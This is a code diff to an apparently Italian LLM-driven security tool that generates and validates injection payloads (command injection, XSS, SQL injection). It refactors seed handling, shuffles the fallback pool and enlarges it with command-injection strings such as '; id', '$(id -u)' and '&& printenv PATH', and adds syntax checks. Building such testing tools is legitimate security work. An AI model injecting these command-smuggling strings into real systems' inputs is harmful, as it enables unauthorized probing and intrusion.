@@ -23,6 +23,7 @@ import logging
 import re
 from collections import Counter
 from difflib import SequenceMatcher
+import random
 import time
 import uuid
 from dataclasses import dataclass
@@ -97,14 +98,28 @@ _CMD_COMMAND_WORD_RE = re.compile(r"[A-Za-z][A-Za-z0-9_-]*")
 _CMD_INJECTION_POOL = (
     "; id",
     "| whoami",
+    "&& hostname",
+    "$(id -u)",
+    "`uname -a`",
+    "; pwd",
+    "| id -un",
     "&& echo KOBRA-CMDi",
-    "$(id)",
-    "`whoami`",
-    "; uname -a",
-    "| hostname",
+    "; uname -r",
+    "| groups",
+    "$(whoami)",
+    "; date",
+    "&& arch",
+    "| uname -m",
     "; echo kobra-marker",
-    "&& pwd",
-    "; id; echo done",
+    "`id`",
+    "&& uptime",
+    "| nproc",
+    "; who",
+    "$(hostname)",
+    "&& printenv PATH",
+    "| tty",
+    "; uname -s",
+    "&& date +%s",
 )
 
 # Esempi concreti conformi a SQLiValidator (niente OR, commenti --/#, ';' o WAITFOR).
@@ -196,6 +211,22 @@ class GeneratorAgent:
         self.payload_validator = payload_validator or PayloadValidator()
         self.sqli_validator = sqli_validator or SQLiValidator()
         Path(self.config.output_dir).mkdir(parents=True, exist_ok=True)
+
+    def _attempt_seed(self, label: str, attempt: int) -> Optional[int]:
+        """Seed per una chiamata al modello.
+
+        - config.seed impostato -> seed deterministico (riproducibile) ma diverso
+          per ogni tentativo, cosi' un retry non ripete lo stesso output.
+        - config.seed = None (default) -> None: Ollama randomizza ad ogni chiamata,
+          quindi ogni ESECUZIONE del tool produce payload diversi. Senza questo, un
+          seed calcolato dall'hash degli input restava costante tra le run e il
+          modello restituiva sempre gli stessi payload.
+        """
+        if not self.config.vary_seed_per_attempt:
+            return self.config.seed
+        if self.config.seed is not None:
+            return abs(hash(f"{self.config.seed}::{label}::{attempt}")) & 0x7FFFFFFF
+        return None
 
     def generate(
         self,
@@ -296,11 +327,7 @@ class GeneratorAgent:
         for attempt in range(1, self.config.max_retries + 1):
             raw_output = ""
             try:
-                batch_seed: Optional[int] = None
-                if self.config.vary_seed_per_attempt:
-                    batch_seed = abs(hash(
-                        f"{vuln_type}::{dbms}::{filter_description}::{attempt}"
-                    )) & 0x7FFFFFFF
+                batch_seed = self._attempt_seed(f"{vuln_type}::{dbms}::{filter_description}", attempt)
                 raw_output = self._call_ollama(messages, seed=batch_seed)
                 logger.debug("Risposta grezza ricevuta (%d caratteri)", len(raw_output))
                 result = self._parse_output(
@@ -839,11 +866,7 @@ class GeneratorAgent:
                     avoid_payloads=avoid_payloads,
                     avoid_families=sorted(avoid_families),
                 )
-                repair_seed: Optional[int] = None
-                if self.config.vary_seed_per_attempt:
-                    repair_seed = abs(hash(
-                        f"{payload_id}::xss::{repair_attempt}"
-                    )) & 0x7FFFFFFF
+                repair_seed = self._attempt_seed(f"{payload_id}::xss", repair_attempt)
                 try:
                     raw_repair = self._call_ollama(repair_messages, seed=repair_seed)
                     repair_raw_outputs.append(raw_repair)
@@ -1629,11 +1652,7 @@ Non aggiungere testo fuori dal JSON.
                     repair_attempt=repair_attempt,
                     avoid_payloads=avoid_payloads,
                 )
-                repair_seed: Optional[int] = None
-                if self.config.vary_seed_per_attempt:
-                    repair_seed = abs(hash(
-                        f"{payload_id}::sqli::{dbms}::{repair_attempt}"
-                    )) & 0x7FFFFFFF
+                repair_seed = self._attempt_seed(f"{payload_id}::sqli::{dbms}", repair_attempt)
                 try:
                     raw_repair = self._call_ollama(repair_messages, seed=repair_seed)
                     repair_raw_outputs.append(raw_repair)
@@ -1741,6 +1760,22 @@ Non aggiungere testo fuori dal JSON.
                 "Il frammento contiene caratteri spuri ({ o }) estranei a un comando "
                 "shell semplice: sono un artefatto da rimuovere."
             )
+        # Artefatto tipico del modello: doppio dollaro. In shell $$ e' il PID,
+        # quindi $$(cmd) NON e' una command substitution ed e' un errore di
+        # sintassi. Va rifiutato e rigenerato.
+        if "$$" in text:
+            issues.append(
+                "Il frammento contiene '$$' (in shell e' il PID, non una command "
+                "substitution): $$(cmd) e' malformato. Usa $(cmd) con un solo dollaro."
+            )
+        # Delimitatori di sostituzione sbilanciati.
+        if text.count("$(") != text.count(")") and text.count("$(") > 0:
+            issues.append(
+                "Command substitution sbilanciata: il numero di '$(' non corrisponde "
+                "a quello di ')'."
+            )
+        if text.count("`") % 2:
+            issues.append("Backtick di command substitution non bilanciati.")
         # Deve esistere un'ancora di concatenazione: senza di essa l'input finisce
         # come semplice argomento del comando ospite (es. ping <input>) e non
         # esegue nulla di nuovo.
@@ -1776,8 +1811,15 @@ Non aggiungere testo fuori dal JSON.
         current_candidate: PayloadCandidate,
         candidates_by_id: dict[str, PayloadCandidate],
     ) -> Optional[PayloadCandidate]:
-        """Sintetizza un frammento cmd realistico e distinto dal pool."""
-        for raw in _CMD_INJECTION_POOL:
+        """Sintetizza un frammento cmd realistico e distinto dal pool.
+
+        L'ordine del pool e' mescolato (deterministico solo se config.seed e'
+        impostato), cosi' run diverse ottengono frammenti diversi invece di
+        pescare sempre i primi in ordine fisso.
+        """
+        pool = list(_CMD_INJECTION_POOL)
+        random.Random(self.config.seed).shuffle(pool) if self.config.seed is not None else random.shuffle(pool)
+        for raw in pool:
             replacement = PayloadCandidate(
                 id=payload_id,
                 raw=raw,
